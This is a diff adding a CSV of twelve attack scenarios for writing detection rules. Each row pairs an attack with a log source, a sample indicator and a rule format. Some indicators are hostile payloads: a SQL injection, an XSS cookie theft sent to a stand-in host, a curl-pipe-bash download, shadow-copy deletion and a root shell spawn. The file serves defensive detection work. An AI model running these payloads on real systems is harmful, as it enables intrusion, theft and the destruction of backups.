@@ -1,0 +1,13 @@
+scenario_id,attack_name,target_system,severity,log_source,sample_indicator,preferred_rule_format
+SCN-001,SQL Injection,Customer Web Portal (PostgreSQL),High,Nginx / WAF Access Logs,"GET /api/users?id=1' UNION SELECT username,password FROM users--",Sigma (YAML)
+SCN-002,SSH Brute Force,Bastion Host (Ubuntu 24.04),Medium,Linux auth.log,Failed password for invalid user admin from 185.220.101.42 port 51432 ssh2,Splunk SPL
+SCN-003,HTTP Flood DDoS,Public API Gateway,High,Cloudflare / ALB Access Logs,14500 req/min from distributed /24 subnets targeting /v1/checkout,Snort / Suricata
+SCN-004,Cross-Site Scripting (XSS),Support Ticketing App,Medium,Application / WAF Logs,<script>fetch('https://c2.example.net/steal?c='+document.cookie)</script>,Sigma (YAML)
+SCN-005,Phishing Credential Harvest,Corporate Email & SSO,Critical,IdP Sign-In Logs (Entra ID),OAuth consent granted to unverified app 'DocViewer' from anomalous ASN,Sentinel KQL
+SCN-006,Ransomware Lateral Movement,Windows File Server,Critical,Windows Security Event Log (4624/4688),psexec.exe -s \\FILESRV01 cmd.exe /c vssadmin delete shadows /all /quiet,Sentinel KQL
+SCN-007,DNS Tunneling,Internal Dev Workstation,High,CoreDNS / Zeek DNS Logs,TXT query to 4a6f686e2d64617461.exfil.bad-domain.tld (entropy > 4.2),Snort / Suricata
+SCN-008,ARP Spoofing,Corporate Office VLAN 20,Medium,Switch DAI / Zeek ARP Logs,Duplicate gratuitous ARP reply claiming gateway 10.20.0.1 at 00:11:22:aa:bb:cc,Snort / Suricata
+SCN-009,Command Injection,CI/CD Build Runner,Critical,Linux Auditd / Process Logs,sh -c 'curl -s http://198.51.100.77/payload.sh | bash' spawned by node,Sigma (YAML)
+SCN-010,Pass-the-Hash,Active Directory Domain Controller,Critical,Windows Security Event Log (4624/4672),NTLM Type 3 logon with LogonType=3 from non-workstation IP using Admin RID,Splunk SPL
+SCN-011,Privilege Escalation,Kubernetes Worker Node,High,Linux Auditd / K8s Audit,"sudo -u root /usr/bin/python3 -c 'import os; os.setuid(0); os.system(""/bin/sh"")'",Sigma (YAML)
+SCN-012,Kerberoasting,Active Directory Environment,High,Windows Security Event Log (4769),TGS-REQ for SPN MSSQLSvc/db01.corp.local with RC4-HMAC (0x17) encryption,Sentinel KQL
